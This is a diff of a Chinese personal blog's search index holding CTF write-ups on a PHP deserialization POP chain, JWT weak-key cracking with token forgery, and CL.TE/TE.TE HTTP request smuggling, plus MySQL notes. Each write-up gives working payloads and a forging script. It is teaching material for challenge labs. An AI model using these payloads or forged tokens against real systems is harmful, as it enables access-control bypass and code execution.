+O:4:”Show”:2:{s:6:”source”;r:1;s:3:”str”;O:4:”Test”:1:{s:1:”p”;O:8:”Modifier”:1:{s:6:”%00*%00var”;s:8:”flag.php”;}}}在*前后加上%00（尽量整个字符串都url编码，这里懒得编码了）
+
+get传参序列化字符串
+并没有显示flag,猜测文件并没有直接输出flag而是设置在变量中，所以把Modifier类的var属性设置为php:&#x2F;&#x2F;filter&#x2F;read&#x3D;convert.base64-encode&#x2F;resource&#x3D;flag.php拿到文件的base64编码
+然后解码得到flag
+]]></content>
+      <tags>
+        <tag>解题wp</tag>
+        <tag>反序列化</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>MySQL(3)</title>
+    <url>/2026/04/02/MySQL%E5%91%BD%E4%BB%A4-3/</url>
+    <content><![CDATA[一.用户管理1. 创建用户基本格式create user &#x27;username&#x27;@&#x27;localhost&#x27; identified by &#x27;password&#x27;;#&#x27;username&#x27;表示安创建的用尸的用尸名#&#x27;localhost&#x27;表示用户可以通过连接到MySQL服务器的本地主机,用‘%’表示允许来自任何主机的连接。#&#x27;password&#x27;表示要创建的用户的密码
+2. 删除用户基本格式drop user &#x27;username&#x27;@&#x27;localhost&#x27;;#&#x27;username&#x27;表示要删除的用户名
+3. 赋予用户权限基本格式grant 权限 on 数据库名.表名 to 用户名@主机名# 多个权限之间用逗号隔开# 数据库名和表名用*代替分别代表所有数据库和所有表# all privileges 表示赋予所有权限
+实例GRANT SELECT, INSERT ON database_name.table_name TO &#x27;username&#x27;@&#x27;localhost&#x27;;# 给予用户名=username的用户数据库database_name的表table_name的SELECT和INSERT权限
+4. 取消用户权限基本格式revoke 权限 on 数据库名.表名 from 用户名@主机名
+实例REVOKE SELECT, INSERT ON database_name.table_name FROM &#x27;username&#x27;@&#x27;localhost&#x27;;# 取消用户名=username的用户数据库database_name的表table_name的SELECT和INSERT权限
+
+5. 查看用户权限基本格式show grants for 用户名@主机名
+实例SHOW GRANTS FOR &#x27;username&#x27;@&#x27;localhost&#x27;;# 查看用户名=username的用户的所有权限
+权限列表
+
+
+权限
+描述
+
+
+
+all privileges
+赋予所有权限
+
+
+select
+查询
+
+
+insert
+插入
+
+
+update
+更新
+
+
+delete
+删除
+
+
+create
+创建
+
+
+drop
+删除
+
+
+alter
+修改
+
+
+二.数据的约束1. 约束类型
+
+
+约束
+描述
+
+
+
+not null
+不允许为空
+
+
+unique
+唯一
+
+
+primary key
+主键
+
+
+default（默认值）
+当列为空时，显示默认值
+
+
+2. 在创建表时添加约束基本格式create table 表名 (    列名 数据类型 约束,    列名 数据类型 约束,    ...);
+3. 在表创建后修改约束基本格式alter table 表名 modify 列名 数据类型 约束;
+删除约束基本格式alter table 表名 modify 列名 数据类型;# 不加约束，默认为允许null
+
+
+
+
+]]></content>
+      <tags>
+        <tag>MySQL</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>MySQL命令(2)</title>
     <url>/2026/04/01/MySQL%E5%91%BD%E4%BB%A4-2/</url>
     <content><![CDATA[一.插入数据INSERT INTO 表名 (列名1,列名2,列名...)values (列值1值,列值2,列值3...);
@@ -559,6 +753,158 @@ _ 通配符（匹配任意一个字符）SELECT * FROM products WHERE product_na
 ]]></content>
       <tags>
         <tag>MySQL</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>HTTP请求走私-CL.TE与TE.TE(黑市smuggling题解)</title>
+    <url>/2026/08/17/HTTP%E8%AF%B7%E6%B1%82%E8%B5%B0%E7%A7%81-CL.TE%E4%B8%8ETE.TE-%E9%BB%91%E5%B8%82smuggling%E9%A2%98%E8%A7%A3/</url>
+    <content><![CDATA[
+
+一.请求走私原理为什么会存在：反向代理架构里，前端代理（counter&#x2F;柜台）收到请求后要转发给后端应用（warehouse&#x2F;后仓），两边都要确定”这个请求的 body 在哪结束、下一个请求从哪开始”。如果前端和后端对同一个请求的边界判定不一致，攻击者就可以把一个请求”藏”进 body 里，让它在前端眼里是数据、在后端眼里是独立请求——这就是 HTTP 请求走私（HTTP Request Smuggling）。
+判定边界的两个头：
+
+Content-Length: N：body 固定 N 字节
+Transfer-Encoding: chunked：body 按分块编码，读到 0\r\n\r\n 结束
+
+RFC 9112 要求两者同时出现时应以 TE 为准（或直接拒绝），但现实中的组件各不相同，于是有了三种经典形态：
+
+
+
+形态
+前端
+后端
+说明
+
+
+
+CL.TE
+信 CL
+信 TE
+前端按 CL 转发，后端读完 0\r\n\r\n 后把剩余字节当新请求
+
+
+TE.CL
+信 TE
+信 CL
+后端按 CL 只读一部分，剩余的成走私请求
+
+
+TE.TE
+对 TE 头解析不同
+同左
+头混淆（空格&#x2F;大小写&#x2F;重复），一边认为有 TE 一边认为没有
+
+
+危害：绕过前端 ACL（前端拦截的路径走私直达后端）、劫持其他用户的请求&#x2F;响应、缓存投毒等。本题考的就是第一条：/flag1 /flag2 被前端巡逻队拦截（直接访问 403 逮捕页），走私绕过它。
+二.题目侦察浏览器抓包逛一遍站点，拿到地图：
+
+/ 黑市主页：暗示 /hint 有引路人
+/hint：给了一张 guest JWT 和一张候选密钥表
+/stage1 黑商1：“先让柜台只看货箱长度，再让后仓按分块清点。目标货物：&#x2F;flag1 记得带上能证明你是高级买家的票据。” → CL.TE 提示
+/stage2 黑商2：“冒号前多了一粒灰……Transfer-Encoding 后的空隙，可能就是黑市小巷” → TE.TE 提示
+/flag1 /flag2：直接 GET → 403 逮捕页（”你已因尝试获取flag被逮捕！”）
+
+/hint 给出的关键信息：
+guest JWT:eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJ0cmF2ZWxlciIsInJvbGUiOiJndWVzdCIsInNjb3BlIjoicmVhZCJ9.CG6d0k62ZfRAcq9kdqz3TQIZ6irniRCrQLyqh9WbnM8payload: &#123;&quot;sub&quot;:&quot;traveler&quot;,&quot;role&quot;:&quot;guest&quot;,&quot;scope&quot;:&quot;read&quot;&#125;候选密钥（印章油墨）: MoeCTF / xdu / xidian / xdsec / L / welcome / happy / fish提示：高级买家的票据写着 role=admin，交易范围必须盖成 scope=flags
+
+三.前置：JWT弱密钥爆破与伪造HS256 对称签名，密钥就在 8 个候选词里。脚本逐词验签：
+import hmac, hashlib, base64, jsonb64e = lambda b: base64.urlsafe_b64encode(b).rstrip(b&quot;=&quot;).decode()header  = &quot;eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9&quot;payload = &quot;eyJzdWIiOiJ0cmF2ZWxlciIsInJvbGUiOiJndWVzdCIsInNjb3BlIjoicmVhZCJ9&quot;sig     = &quot;CG6d0k62ZfRAcq9kdqz3TQIZ6irniRCrQLyqh9WbnM8&quot;words   = [&quot;MoeCTF&quot;,&quot;xdu&quot;,&quot;xidian&quot;,&quot;xdsec&quot;,&quot;L&quot;,&quot;welcome&quot;,&quot;happy&quot;,&quot;fish&quot;]for w in words:    if b64e(hmac.new(w.encode(), f&quot;&#123;header&#125;.&#123;payload&#125;&quot;.encode(), hashlib.sha256).digest()) == sig:        print(&quot;[+] secret =&quot;, w)   # -&gt; fish        break# 伪造 admin 票据：只改 payload，用同一个密钥重新签名p = b64e(json.dumps(&#123;&quot;sub&quot;:&quot;traveler&quot;,&quot;role&quot;:&quot;admin&quot;,&quot;scope&quot;:&quot;flags&quot;&#125;, separators=(&quot;,&quot;,&quot;:&quot;)).encode())new_jwt = f&quot;&#123;header&#125;.&#123;p&#125;.&quot; + b64e(hmac.new(b&quot;fish&quot;, f&quot;&#123;header&#125;.&#123;p&#125;&quot;.encode(), hashlib.sha256).digest())print(new_jwt)
+
+得到 admin 票据（后面全程用它）：
+eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJ0cmF2ZWxlciIsInJvbGUiOiJhZG1pbiIsInNjb3BlIjoiZmxhZ3MifQ.EQmuoZNLf5aUF-WJ1MdjUFZJgPilOkgJRjXawdvIooI
+
+四.Stage1：CL.TE 走私1.构造走私报文浏览器随便抓一个 /stage1 的包 Send to Repeater，改成如下结构：
+POST / HTTP/1.1Host: 192.168.43.33:3280Content-Type: application/x-www-form-urlencodedContent-Length: 230Transfer-Encoding: chunked0GET /flag1 HTTP/1.1Host: 192.168.43.33:3280Authorization: Bearer &lt;admin JWT&gt;
+
+要点（bp 里操作）：
+
+方法改 POST，路径随意（/ /stage1 都行）
+同时保留 Content-Length 和 Transfer-Encoding: chunked 两个头
+body 先写一个 chunked 终止块：0 + 空行（实际字节是 0\r\n\r\n）
+终止块后面紧跟走私请求：请求行 + Host + Authorization: Bearer &lt;JWT&gt; + 结束空行
+bp 的 Repeater 默认勾着 Update Content-Length，Send 时会自动把外层 CL 重算成 body 总字节数——这个一定要开着，手数必错（后面有血泪教训）
+
+原理：前端（柜台）信 CL，把整个 body（终止块+走私请求，230 字节）当作数据整体转发；后端（后仓）信 TE，读到 0\r\n\r\n 认为第一个请求结束，剩下的字节就是它视角里的下一个请求——绕过了前端对 /flag1 的拦截。
+2.单级走私 → 还是403Send 之后拿到第二个响应，却是 403。这里踩了几个坑，每个坑的”验尸”过程比结果更有复习价值：
+坑一：没有 TE 头 → 服务器挂死只写 Content-Length: 999 不写 Transfer-Encoding，走私根本不发生：后端老老实实等 999 字节 body，实际只发了 230，连接直接超时无响应。CL+TE 同时存在才是走私开关。
+坑二：JWT 断行 → 「票据无效」从浏览器复制 JWT 时被折成三行：
+Authorization: BearereyJhbGciOiJIUzI1NiIsInR5cCI6...EQmuoZNLf5aUF-WJ1MdjUFZJgPilOkgJRjXawdvIooI
+
+HTTP 头的值不允许裸换行。走私请求到达后端验票失败，返回 403 标题是「票据无效」的页面。注意这和「你已因尝试获取flag被逮捕」是两个不同的 403——这两种 403 页面是本题最重要的 oracle：出现”票据无效”说明走私通道已通、票据没被读对；出现”逮捕”说明走私结构本身没过关。
+坑三：走私深度不够JWT 完整一行了，单级走私还是 403「逮捕」。这道题（旧实例）要求”隐秘的小道”&#x3D; 多级走私：走私出去的请求自己又是一个 CL+TE 矛盾请求，再走私一层，第二级才到达真正验票的后仓。
+3.多级走私 → flag1在单级外面再套一层，即”走私请求 &#x3D; POST &#x2F;stage1 且自带 CL+TE 矛盾”：
+POST / HTTP/1.1Host: 192.168.43.33:3280Content-Length: 330Transfer-Encoding: chunked0POST /stage1 HTTP/1.1Host: 192.168.43.33:3280Content-Length: 225Transfer-Encoding: chunked0GET /flag1 HTTP/1.1Host: 192.168.43.33:3280Authorization: Bearer &lt;admin JWT&gt;
+
+同一个连接后面再跟一个正常请求（走私请求的响应会顶到它的响应位），Send：
+HTTP/1.1 200 OK        ← 外层 POST / 的响应HTTP/1.1 200 OK        ← 一级走私 POST /stage1 的响应HTTP/1.1 200 OKContent-Length: 27Content-Type: text/plainflag1: moectf&#123;Y0u_have_m4r    ← 二级走私的响应！HTTP/1.1 200 OK        ← 跟随请求的响应
+
+
+4.插叙：Content-Length 到底从哪开始数手搓走私死得最惨的就是 CL。规则一句话：CL &#x3D; 从请求头结束空行之后的第一个字节，到报文最后一个字节。头部分（含 CL 行自己、含头部结束空行）一个字节都不算。
+以上面单级走私为例，body 的字节构成：
+ 3   0\r\n                              终止块大小行 2   \r\n                               终止块结束空行21   GET /flag1 HTTP/1.1\r\n26   Host: 192.168.43.33:3280\r\n170  Authorization:Bearer &lt;JWT&gt;\r\n     JWT 有 147 字符24   Connection: keep-alive\r\n 2   \r\n                               走私请求结束空行───248  Content-Length 应填的值
+
+血泪点：
+
+\r\n 是 2 字节不是 1，每行末尾都有
+走私请求最后的空行也算在 CL 里，漏了正好差 2
+CL 大了 → 后端等数据挂起无响应；CL 小了 → 走私请求被拦腰截断
+手数 JWT&#x2F;Host 行极容易错（我手算 145，实际 147），永远让程序算或让 bp 的 Update Content-Length 代劳
+
+五.Stage2：TE.TE 头混淆走私黑商2 的暗号：“两边都认识 TE 的名号，可他们读招牌的脾气不同。让前门觉得这不是那张招牌，让后门照常按 TE 的规矩收货。” —— 经典 TE.TE。
+「冒号前多了一粒灰」：把 TE 头写成冒号前带空格的非法形式：
+POST /stage2 HTTP/1.1Host: 192.168.43.33:3280Content-Length: 230Transfer-Encoding : chunked                ↑ 冒号前这个空格就是&quot;黑市小巷&quot;0GET /flag2 HTTP/1.1Host: 192.168.43.33:3280Authorization: Bearer &lt;admin JWT&gt;
+
+严格解析的前端认为 Transfer-Encoding （带尾空格的头名）不是 TE 头，于是按 CL 读 body 转发；宽松解析的后端仍然认它是 TE，按 chunked 清点——走私成立。这里有两个实例相关的坑：
+
+外层路径要发 POST /stage2（发 POST / 不触发这个走私分支，直接变成普通请求）
+标准写法 Transfer-Encoding: chunked 反而 403（前端也认了，走的是 Stage1 的拦截逻辑）
+
+Send，第二个响应：
+flag2: 3d_http_5mu6g1!n6
+
+六.拼合与总结flag1: moectf&#123;Y0u_have_m4rflag2: 3d_http_5mu6g1!n6&#125;拼合 → moectf&#123;Y0u_have_m4r3d_http_5mu6g1!n6&#125;
+
+（Y0u_have_m4r3d_http_5mu6g1!n6 &#x3D; “You have mastered http smuggling”）
+复习清单：
+
+走私开关 &#x3D; Content-Length + Transfer-Encoding 同时存在的矛盾；只写 CL 就是被当普通请求处理
+CL 计数起点 &#x3D; 头部结束空行之后；\r\n 算 2 字节；走私请求末尾空行要算；交给 bp 的 Update Content-Length
+JWT 必须完整一行；走私请求的结束 \r\n\r\n 不能丢（少了走私数据会被丢弃）
+票据只走 Authorization: Bearer，Cookie 后端根本不读
+两种 403 是诊断 oracle：「逮捕」&#x3D; 走私结构没过，「票据无效」&#x3D; 通道通了票没传对
+动态靶机会重部署，走私深度（单级&#x2F;多级）、触发路径（POST &#x2F; 还是 POST &#x2F;stage2）都可能变，先小步探测再上完整 payload
+TE.TE 常见混淆位：冒号前空格、冒号后 tab、值大小写、值前后空格——逐个试，看哪边”不认识”
+
+参考与延伸
+PortSwigger Web Security Academy - HTTP request smuggling（bp 官方教程，全套实验强烈推荐）
+RFC 9112 §6（Message Body 的 CL&#x2F;TE 处理规则）
+
+]]></content>
+      <tags>
+        <tag>JWT</tag>
+        <tag>HTTP请求走私</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>[NPUCTF2020]ReadlezPHP,反序列化漏洞</title>
+    <url>/2026/05/16/NPUCTF2020-ReadlezPHP-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%BC%8F%E6%B4%9E/</url>
+    <content><![CDATA[进入题目，查看网页源码
+发现可疑网址，点击进入
+找到题目代码，是反序列化题目核心代码为：public function __destruct()&#123;        $a = $this-&gt;a;        $b = $this-&gt;b;        echo $b($a);    &#125;
+可以构造变量a—&gt;phpinfo()，变量b—&gt;assert；组合起来后—&gt;assert(phpinfo()),使代码执行phpinfo()assert()函数的功能：
+在 PHP 8 以前的版本（如 5.x），assert() 的参数可以是字符串，并会像 eval() 一样被执行
+
+构造出序列化字符串
+O:8:”HelloPhp”:2:{s:1:”a”;s:9:”phpinfo()”;s:1:”b”;s:6:”assert”;}
+
+get传输使网页执行phpinfo()
+传输之前要把source参数去掉，否则会优先执行highlight_file(FILE);的结果而覆盖phpinfo()的执行结果
+
+ctrl+f搜索flag查找到flag
+]]></content>
+      <tags>
+        <tag>解题wp</tag>
+        <tag>反序列化</tag>
       </tags>
   </entry>
   <entry>
@@ -802,182 +1148,6 @@ datetime default current_timestamp on update current_timestamp;
       </tags>
   </entry>
   <entry>
-    <title>[MRCTF2020]Ezpop,构造反序列化pop链</title>
-    <url>/2026/05/13/MRCTF2020-Ezpop-%E6%9E%84%E9%80%A0%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96pop%E9%93%BE/</url>
-    <content><![CDATA[拿到题目后先解析代码class Modifier &#123;    protected  $var;    public function append($value)&#123;        include($value);    &#125;    public function __invoke()&#123;        $this-&gt;append($this-&gt;var);    &#125;&#125;class Show&#123;    public $source;    public $str;    public function __construct($file=&#x27;index.php&#x27;)&#123;        $this-&gt;source = $file;        echo &#x27;Welcome to &#x27;.$this-&gt;source.&quot;&lt;br&gt;&quot;;    &#125;    public function __toString()&#123;        return $this-&gt;str-&gt;source;    &#125;    public function __wakeup()&#123;        if(preg_match(&quot;/gopher|http|file|ftp|https|dict|\.\./i&quot;, $this-&gt;source)) &#123;            echo &quot;hacker&quot;;            $this-&gt;source = &quot;index.php&quot;;        &#125;    &#125;&#125;class Test&#123;    public $p;    public function __construct()&#123;        $this-&gt;p = array();    &#125;    public function __get($key)&#123;        $function = $this-&gt;p;        return $function();    &#125;&#125;if(isset($_GET[&#x27;pop&#x27;]))&#123;    @unserialize($_GET[&#x27;pop&#x27;]);&#125;else&#123;    $a=new Show;    highlight_file(__FILE__);&#125;
-从代码中可以看出
-Modifier类是一个过滤器类，用于过滤输入的文件路径
-Show类是一个显示类，用于显示文件内容
-Test类是一个测试类，用于测试Modifier类的过滤功能
-__wakeup方法用于在反序列化时检查文件路径是否包含特殊字符，如有则过滤
-
-构造pop链1. 发现Modifier类中有include函数,可以作为突破口，把flag.php包含进来查看flag，但是有__invoke方法，所以只有它被当成函数执行的时候才会执行2. 又发现Test类中有__get方法，它把$p变量当成了函数执行，所以可以把$p变量的值设置为Modifier类的实例，这样就可以在__get方法中调用Modifier类的__invoke方法，从而包含flag.php文件，但是只有调用不存在或无法访问的属性时才会调用__get方法3. 发现Show类中__toString方法，它调用了$str变量的source属性，可以把$str变量的值设置为Test类的实例，因为Test中没有source属性，所以这样就可以在__toString方法中调用Test类的__get方法，但是只有它被当成字符串执行时才会调用__toString方法4. 而Show中的construct方法把source属性当成了字符串执行，所以可以把source属性的值设置为Show类的实例，这样就可以在__construct方法中调用Show类的__toString方法，从而包含flag.php文件执行pop链把Modifier类的var属性设置为flag.php,然后各种赋值，最后序列化class Modifier&#123;    protected  $var = &#x27;flag.php&#x27;;    public function append($value)    &#123;        include($value);    &#125;    public function __invoke()    &#123;        $this-&gt;append($this-&gt;var);    &#125;&#125;
-$a = new Modifier;$b = new Show();$c = new Test;$c-&gt;p = $a;$b-&gt;str = $c;$b-&gt;source = $b;echo serialize($b);
-得到序列化字符串
-O:4:”Show”:2:{s:6:”source”;r:1;s:3:”str”;O:4:”Test”:1:{s:1:”p”;O:8:”Modifier”:1:{s:6:”%00*%00var”;s:8:”flag.php”;}}}在*前后加上%00（尽量整个字符串都url编码，这里懒得编码了）
-
-get传参序列化字符串
-并没有显示flag,猜测文件并没有直接输出flag而是设置在变量中，所以把Modifier类的var属性设置为php:&#x2F;&#x2F;filter&#x2F;read&#x3D;convert.base64-encode&#x2F;resource&#x3D;flag.php拿到文件的base64编码
-然后解码得到flag
-]]></content>
-      <tags>
-        <tag>解题wp</tag>
-        <tag>反序列化</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>HTTP请求走私-CL.TE与TE.TE(黑市smuggling题解)</title>
-    <url>/2026/08/17/HTTP%E8%AF%B7%E6%B1%82%E8%B5%B0%E7%A7%81-CL.TE%E4%B8%8ETE.TE-%E9%BB%91%E5%B8%82smuggling%E9%A2%98%E8%A7%A3/</url>
-    <content><![CDATA[
-
-一.请求走私原理为什么会存在：反向代理架构里，前端代理（counter&#x2F;柜台）收到请求后要转发给后端应用（warehouse&#x2F;后仓），两边都要确定”这个请求的 body 在哪结束、下一个请求从哪开始”。如果前端和后端对同一个请求的边界判定不一致，攻击者就可以把一个请求”藏”进 body 里，让它在前端眼里是数据、在后端眼里是独立请求——这就是 HTTP 请求走私（HTTP Request Smuggling）。
-判定边界的两个头：
-
-Content-Length: N：body 固定 N 字节
-Transfer-Encoding: chunked：body 按分块编码，读到 0\r\n\r\n 结束
-
-RFC 9112 要求两者同时出现时应以 TE 为准（或直接拒绝），但现实中的组件各不相同，于是有了三种经典形态：
-
-
-
-形态
-前端
-后端
-说明
-
-
-
-CL.TE
-信 CL
-信 TE
-前端按 CL 转发，后端读完 0\r\n\r\n 后把剩余字节当新请求
-
-
-TE.CL
-信 TE
-信 CL
-后端按 CL 只读一部分，剩余的成走私请求
-
-
-TE.TE
-对 TE 头解析不同
-同左
-头混淆（空格&#x2F;大小写&#x2F;重复），一边认为有 TE 一边认为没有
-
-
-危害：绕过前端 ACL（前端拦截的路径走私直达后端）、劫持其他用户的请求&#x2F;响应、缓存投毒等。本题考的就是第一条：/flag1 /flag2 被前端巡逻队拦截（直接访问 403 逮捕页），走私绕过它。
-二.题目侦察浏览器抓包逛一遍站点，拿到地图：
-
-/ 黑市主页：暗示 /hint 有引路人
-/hint：给了一张 guest JWT 和一张候选密钥表
-/stage1 黑商1：“先让柜台只看货箱长度，再让后仓按分块清点。目标货物：&#x2F;flag1 记得带上能证明你是高级买家的票据。” → CL.TE 提示
-/stage2 黑商2：“冒号前多了一粒灰……Transfer-Encoding 后的空隙，可能就是黑市小巷” → TE.TE 提示
-/flag1 /flag2：直接 GET → 403 逮捕页（”你已因尝试获取flag被逮捕！”）
-
-/hint 给出的关键信息：
-guest JWT:eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJ0cmF2ZWxlciIsInJvbGUiOiJndWVzdCIsInNjb3BlIjoicmVhZCJ9.CG6d0k62ZfRAcq9kdqz3TQIZ6irniRCrQLyqh9WbnM8payload: &#123;&quot;sub&quot;:&quot;traveler&quot;,&quot;role&quot;:&quot;guest&quot;,&quot;scope&quot;:&quot;read&quot;&#125;候选密钥（印章油墨）: MoeCTF / xdu / xidian / xdsec / L / welcome / happy / fish提示：高级买家的票据写着 role=admin，交易范围必须盖成 scope=flags
-
-三.前置：JWT弱密钥爆破与伪造HS256 对称签名，密钥就在 8 个候选词里。脚本逐词验签：
-import hmac, hashlib, base64, jsonb64e = lambda b: base64.urlsafe_b64encode(b).rstrip(b&quot;=&quot;).decode()header  = &quot;eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9&quot;payload = &quot;eyJzdWIiOiJ0cmF2ZWxlciIsInJvbGUiOiJndWVzdCIsInNjb3BlIjoicmVhZCJ9&quot;sig     = &quot;CG6d0k62ZfRAcq9kdqz3TQIZ6irniRCrQLyqh9WbnM8&quot;words   = [&quot;MoeCTF&quot;,&quot;xdu&quot;,&quot;xidian&quot;,&quot;xdsec&quot;,&quot;L&quot;,&quot;welcome&quot;,&quot;happy&quot;,&quot;fish&quot;]for w in words:    if b64e(hmac.new(w.encode(), f&quot;&#123;header&#125;.&#123;payload&#125;&quot;.encode(), hashlib.sha256).digest()) == sig:        print(&quot;[+] secret =&quot;, w)   # -&gt; fish        break# 伪造 admin 票据：只改 payload，用同一个密钥重新签名p = b64e(json.dumps(&#123;&quot;sub&quot;:&quot;traveler&quot;,&quot;role&quot;:&quot;admin&quot;,&quot;scope&quot;:&quot;flags&quot;&#125;, separators=(&quot;,&quot;,&quot;:&quot;)).encode())new_jwt = f&quot;&#123;header&#125;.&#123;p&#125;.&quot; + b64e(hmac.new(b&quot;fish&quot;, f&quot;&#123;header&#125;.&#123;p&#125;&quot;.encode(), hashlib.sha256).digest())print(new_jwt)
-
-得到 admin 票据（后面全程用它）：
-eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJ0cmF2ZWxlciIsInJvbGUiOiJhZG1pbiIsInNjb3BlIjoiZmxhZ3MifQ.EQmuoZNLf5aUF-WJ1MdjUFZJgPilOkgJRjXawdvIooI
-
-四.Stage1：CL.TE 走私1.构造走私报文浏览器随便抓一个 /stage1 的包 Send to Repeater，改成如下结构：
-POST / HTTP/1.1Host: 192.168.43.33:3280Content-Type: application/x-www-form-urlencodedContent-Length: 230Transfer-Encoding: chunked0GET /flag1 HTTP/1.1Host: 192.168.43.33:3280Authorization: Bearer &lt;admin JWT&gt;
-
-要点（bp 里操作）：
-
-方法改 POST，路径随意（/ /stage1 都行）
-同时保留 Content-Length 和 Transfer-Encoding: chunked 两个头
-body 先写一个 chunked 终止块：0 + 空行（实际字节是 0\r\n\r\n）
-终止块后面紧跟走私请求：请求行 + Host + Authorization: Bearer &lt;JWT&gt; + 结束空行
-bp 的 Repeater 默认勾着 Update Content-Length，Send 时会自动把外层 CL 重算成 body 总字节数——这个一定要开着，手数必错（后面有血泪教训）
-
-原理：前端（柜台）信 CL，把整个 body（终止块+走私请求，230 字节）当作数据整体转发；后端（后仓）信 TE，读到 0\r\n\r\n 认为第一个请求结束，剩下的字节就是它视角里的下一个请求——绕过了前端对 /flag1 的拦截。
-2.单级走私 → 还是403Send 之后拿到第二个响应，却是 403。这里踩了几个坑，每个坑的”验尸”过程比结果更有复习价值：
-坑一：没有 TE 头 → 服务器挂死只写 Content-Length: 999 不写 Transfer-Encoding，走私根本不发生：后端老老实实等 999 字节 body，实际只发了 230，连接直接超时无响应。CL+TE 同时存在才是走私开关。
-坑二：JWT 断行 → 「票据无效」从浏览器复制 JWT 时被折成三行：
-Authorization: BearereyJhbGciOiJIUzI1NiIsInR5cCI6...EQmuoZNLf5aUF-WJ1MdjUFZJgPilOkgJRjXawdvIooI
-
-HTTP 头的值不允许裸换行。走私请求到达后端验票失败，返回 403 标题是「票据无效」的页面。注意这和「你已因尝试获取flag被逮捕」是两个不同的 403——这两种 403 页面是本题最重要的 oracle：出现”票据无效”说明走私通道已通、票据没被读对；出现”逮捕”说明走私结构本身没过关。
-坑三：走私深度不够JWT 完整一行了，单级走私还是 403「逮捕」。这道题（旧实例）要求”隐秘的小道”&#x3D; 多级走私：走私出去的请求自己又是一个 CL+TE 矛盾请求，再走私一层，第二级才到达真正验票的后仓。
-3.多级走私 → flag1在单级外面再套一层，即”走私请求 &#x3D; POST &#x2F;stage1 且自带 CL+TE 矛盾”：
-POST / HTTP/1.1Host: 192.168.43.33:3280Content-Length: 330Transfer-Encoding: chunked0POST /stage1 HTTP/1.1Host: 192.168.43.33:3280Content-Length: 225Transfer-Encoding: chunked0GET /flag1 HTTP/1.1Host: 192.168.43.33:3280Authorization: Bearer &lt;admin JWT&gt;
-
-同一个连接后面再跟一个正常请求（走私请求的响应会顶到它的响应位），Send：
-HTTP/1.1 200 OK        ← 外层 POST / 的响应HTTP/1.1 200 OK        ← 一级走私 POST /stage1 的响应HTTP/1.1 200 OKContent-Length: 27Content-Type: text/plainflag1: moectf&#123;Y0u_have_m4r    ← 二级走私的响应！HTTP/1.1 200 OK        ← 跟随请求的响应
-
-
-4.插叙：Content-Length 到底从哪开始数手搓走私死得最惨的就是 CL。规则一句话：CL &#x3D; 从请求头结束空行之后的第一个字节，到报文最后一个字节。头部分（含 CL 行自己、含头部结束空行）一个字节都不算。
-以上面单级走私为例，body 的字节构成：
- 3   0\r\n                              终止块大小行 2   \r\n                               终止块结束空行21   GET /flag1 HTTP/1.1\r\n26   Host: 192.168.43.33:3280\r\n170  Authorization:Bearer &lt;JWT&gt;\r\n     JWT 有 147 字符24   Connection: keep-alive\r\n 2   \r\n                               走私请求结束空行───248  Content-Length 应填的值
-
-血泪点：
-
-\r\n 是 2 字节不是 1，每行末尾都有
-走私请求最后的空行也算在 CL 里，漏了正好差 2
-CL 大了 → 后端等数据挂起无响应；CL 小了 → 走私请求被拦腰截断
-手数 JWT&#x2F;Host 行极容易错（我手算 145，实际 147），永远让程序算或让 bp 的 Update Content-Length 代劳
-
-五.Stage2：TE.TE 头混淆走私黑商2 的暗号：“两边都认识 TE 的名号，可他们读招牌的脾气不同。让前门觉得这不是那张招牌，让后门照常按 TE 的规矩收货。” —— 经典 TE.TE。
-「冒号前多了一粒灰」：把 TE 头写成冒号前带空格的非法形式：
-POST /stage2 HTTP/1.1Host: 192.168.43.33:3280Content-Length: 230Transfer-Encoding : chunked                ↑ 冒号前这个空格就是&quot;黑市小巷&quot;0GET /flag2 HTTP/1.1Host: 192.168.43.33:3280Authorization: Bearer &lt;admin JWT&gt;
-
-严格解析的前端认为 Transfer-Encoding （带尾空格的头名）不是 TE 头，于是按 CL 读 body 转发；宽松解析的后端仍然认它是 TE，按 chunked 清点——走私成立。这里有两个实例相关的坑：
-
-外层路径要发 POST /stage2（发 POST / 不触发这个走私分支，直接变成普通请求）
-标准写法 Transfer-Encoding: chunked 反而 403（前端也认了，走的是 Stage1 的拦截逻辑）
-
-Send，第二个响应：
-flag2: 3d_http_5mu6g1!n6
-
-六.拼合与总结flag1: moectf&#123;Y0u_have_m4rflag2: 3d_http_5mu6g1!n6&#125;拼合 → moectf&#123;Y0u_have_m4r3d_http_5mu6g1!n6&#125;
-
-（Y0u_have_m4r3d_http_5mu6g1!n6 &#x3D; “You have mastered http smuggling”）
-复习清单：
-
-走私开关 &#x3D; Content-Length + Transfer-Encoding 同时存在的矛盾；只写 CL 就是被当普通请求处理
-CL 计数起点 &#x3D; 头部结束空行之后；\r\n 算 2 字节；走私请求末尾空行要算；交给 bp 的 Update Content-Length
-JWT 必须完整一行；走私请求的结束 \r\n\r\n 不能丢（少了走私数据会被丢弃）
-票据只走 Authorization: Bearer，Cookie 后端根本不读
-两种 403 是诊断 oracle：「逮捕」&#x3D; 走私结构没过，「票据无效」&#x3D; 通道通了票没传对
-动态靶机会重部署，走私深度（单级&#x2F;多级）、触发路径（POST &#x2F; 还是 POST &#x2F;stage2）都可能变，先小步探测再上完整 payload
-TE.TE 常见混淆位：冒号前空格、冒号后 tab、值大小写、值前后空格——逐个试，看哪边”不认识”
-
-参考与延伸
-PortSwigger Web Security Academy - HTTP request smuggling（bp 官方教程，全套实验强烈推荐）
-RFC 9112 §6（Message Body 的 CL&#x2F;TE 处理规则）
-
-]]></content>
-      <tags>
-        <tag>HTTP请求走私</tag>
-        <tag>JWT</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>[NPUCTF2020]ReadlezPHP,反序列化漏洞</title>
